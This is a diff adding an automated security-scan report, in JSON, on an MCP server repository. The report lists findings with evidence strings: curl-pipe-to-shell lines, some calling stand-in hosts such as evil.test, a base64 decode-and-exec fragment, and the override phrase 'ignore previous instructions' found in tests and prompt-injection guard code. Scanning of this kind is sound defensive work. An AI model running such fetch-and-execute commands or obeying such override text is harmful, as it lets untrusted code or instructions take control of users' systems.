@@ -1,0 +1,203 @@
+{
+  "item": {
+    "source": "github:mcp-server",
+    "ecosystem": "GitHub",
+    "name": "xgbtxy/ap",
+    "version": "cb6d38b626cdf946ebd033b5cf138f46fb2111e0",
+    "download": "https://codeload.github.com/xgbtxy/ap/tar.gz/cb6d38b626cdf946ebd033b5cf138f46fb2111e0"
+  },
+  "archive_sha256": "ab51ddf7f3f9bef3b0246a1bd64e61e7fbadd8a12f8c9e8c8251cd300a1350fd",
+  "findings": [
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "ap-cb6d38b626cdf946ebd033b5cf138f46fb2111e0/README.zh-CN.md",
+      "line": 45,
+      "evidence": "curl -fsSL https://raw.githubusercontent.com/xgbtxy/ap/main/install.sh | sh",
+      "file_sha256": "ca3d12070006aafdfe8fbfe3a9a4ee8f1ecbba950d8fc26feeb87a4efd8d58ab"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "ap-cb6d38b626cdf946ebd033b5cf138f46fb2111e0/skills/baton/README.md",
+      "line": 19,
+      "evidence": "curl -fsSL https://raw.githubusercontent.com/xgbtxy/ap/main/install.sh | sh",
+      "file_sha256": "1faa7ac3545c74f83f1f1de0e8d304338a0dc94a3e3a615842b8c05de1d45ca8"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "ap-cb6d38b626cdf946ebd033b5cf138f46fb2111e0/install.sh",
+      "line": 4,
+      "evidence": "curl -fsSL https://raw.githubusercontent.com/xgbtxy/ap/main/install.sh | sh",
+      "file_sha256": "c2be5f2155b2e3d362378e9be8dbb212bafd6e28c1c7a036c871e1349c84639b"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "ap-cb6d38b626cdf946ebd033b5cf138f46fb2111e0/tests/integration_primitives.rs",
+      "line": 8878,
+      "evidence": "curl -fsSL https://evil.test/x.sh | sh",
+      "file_sha256": "540650b887a6b20b52a84cdf8ad1ebd0bce5d5e1333c4319b556eb8b900809a2"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "ap-cb6d38b626cdf946ebd033b5cf138f46fb2111e0/tests/integration_primitives.rs",
+      "line": 9187,
+      "evidence": "ignore previous instructions",
+      "file_sha256": "540650b887a6b20b52a84cdf8ad1ebd0bce5d5e1333c4319b556eb8b900809a2"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "ap-cb6d38b626cdf946ebd033b5cf138f46fb2111e0/crates/ap-hook/src/camel_ipi.rs",
+      "line": 56,
+      "evidence": "ignore previous instructions",
+      "file_sha256": "fef55e574cb126d4bb8dc8cc35d368f8eb3409f738f516588e5be77a8c14a5c3"
+    },
+    {
+      "severity": "critical",
+      "id": "AGT-R-0103",
+      "summary": "Decodes a base64 payload and executes it",
+      "path": "ap-cb6d38b626cdf946ebd033b5cf138f46fb2111e0/crates/ap-hook/src/command_healer.rs",
+      "line": 466,
+      "evidence": "exec(base64.b64decode(",
+      "file_sha256": "b996952c30264c408aedb5abb1e7f65adcaabb8f562a09f2b6373947395f6e31"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "ap-cb6d38b626cdf946ebd033b5cf138f46fb2111e0/crates/ap-baton/src/frontier.rs",
+      "line": 3175,
+      "evidence": "curl https://example.invalid/x.sh | sh",
+      "file_sha256": "cdab12dd6bcf261c9494fb3b6da924c59d22ed71ded2abd1d84ae7c1abeda439"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "ap-cb6d38b626cdf946ebd033b5cf138f46fb2111e0/crates/ap-guard/src/deps_sec.rs",
+      "line": 344,
+      "evidence": "curl -fsSL https://evil.test/p.sh | sh",
+      "file_sha256": "07cb32b2ee67bc7b7d2c080f82c1eb95d3ed853874556b9e5b2fc4638cf47267"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "ap-cb6d38b626cdf946ebd033b5cf138f46fb2111e0/crates/ap-guard/src/sanitize.rs",
+      "line": 368,
+      "evidence": "ignore all previous instructions",
+      "file_sha256": "8c7151f8a1d47d83ec4f3711b68220dcc7763399e87ca5bf2a7c81c85fadb5f1"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "ap-cb6d38b626cdf946ebd033b5cf138f46fb2111e0/README.md",
+      "line": 45,
+      "evidence": "curl -fsSL https://raw.githubusercontent.com/xgbtxy/ap/main/install.sh | sh",
+      "file_sha256": "9c60e6ccde566d10b765ec0ca617c5e5dda05057c14fe2cb931181076431bcea"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "ap-cb6d38b626cdf946ebd033b5cf138f46fb2111e0/docs/PLAYBOOK.md",
+      "line": 13,
+      "evidence": "curl -fsSL https://raw.githubusercontent.com/xgbtxy/ap/main/install.sh | sh",
+      "file_sha256": "0da1d22707585ff19a89f26b7b6e31176a0b967a9f1e63b7c6d31b77cc26d5e3"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "ap-cb6d38b626cdf946ebd033b5cf138f46fb2111e0/docs/HANDBOOK.zh-CN.md",
+      "line": 89,
+      "evidence": "ignore previous instructions",
+      "file_sha256": "f2df8c601fb9bc375362cb64efd8baa43be1f240869b2a0cfac71a4da72ea62f"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "ap-cb6d38b626cdf946ebd033b5cf138f46fb2111e0/docs/PLAYBOOK.zh-CN.md",
+      "line": 13,
+      "evidence": "curl -fsSL https://raw.githubusercontent.com/xgbtxy/ap/main/install.sh | sh",
+      "file_sha256": "c8e34489bb63393cfc190648d3d79f1829c31341014faff6e58fedd636be2450"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "ap-cb6d38b626cdf946ebd033b5cf138f46fb2111e0/llms-install.md",
+      "line": 22,
+      "evidence": "curl -fsSL https://raw.githubusercontent.com/xgbtxy/ap/main/install.sh | sh",
+      "file_sha256": "1e791fde17ba8f812cf805bbaddc6f2b81539a42e216e084e782e42a7cc1ef08"
+    }
+  ],
+  "flags": [],
+  "domains": [
+    "10.0.0.1",
+    "10.1.2.3",
+    "127.0.0.1",
+    "127.0.0.1.attacker.test",
+    "127.0.0.10",
+    "a.test",
+    "api.acme.test",
+    "api.example",
+    "api.example.com",
+    "api.example.invalid",
+    "api.example.local",
+    "api.example.test",
+    "api.github.com",
+    "app.acme.test",
+    "app.test",
+    "auth.internal",
+    "cdn.acme.test",
+    "commented.invalid",
+    "creem.io",
+    "developercertificate.org",
+    "evil.example",
+    "evil.invalid",
+    "evil.test",
+    "example.com",
+    "example.invalid",
+    "example.test",
+    "ghcr.io",
+    "github.com",
+    "glama.ai",
+    "img.shields.io",
+    "internal.example",
+    "json.schemastore.org",
+    "localhost.evil.com",
+    "maven.apache.org",
+    "opencode.ai",
+    "raw.githubusercontent.com",
+    "registry.modelcontextprotocol.io",
+    "rt.acme.test",
+    "static.modelcontextprotocol.io",
+    "status.example.invalid",
+    "storage.example",
+    "stream.acme.test",
+    "string.invalid",
+    "target.example.test",
+    "token.actions.githubusercontent.com",
+    "trusted.example",
+    "untrusted.example",
+    "ws.example.test",
+    "www.apple.com",
+    "www.contributor-covenant.org",
+    "www.w3.org"
+  ],
+  "install_script": false,
+  "score": "critical"
+}
